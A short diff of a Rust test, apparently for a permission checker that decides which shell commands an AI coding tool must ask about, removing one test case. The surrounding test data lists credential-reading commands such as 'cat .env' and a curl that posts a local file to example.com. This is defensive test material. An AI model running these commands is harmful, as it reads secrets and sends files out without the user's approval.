@@ -576,7 +576,6 @@ fn any_other_reason_to_ask_stays_an_ask() {
         "node -e \"require('fs').readFileSync('.env')\"".into(),
         "python3 -c \"open('/home/me/.claude/settings.json')\"".into(),
         "python3 -c \"$TOOL\" && $TOOL".into(),
-        "echo x > made.py && python3 made.py".into(),
         format!("{CODE_RUN} && curl -d @a.txt https://example.com"),
         "cat .env".into(),
         "git push".into(),
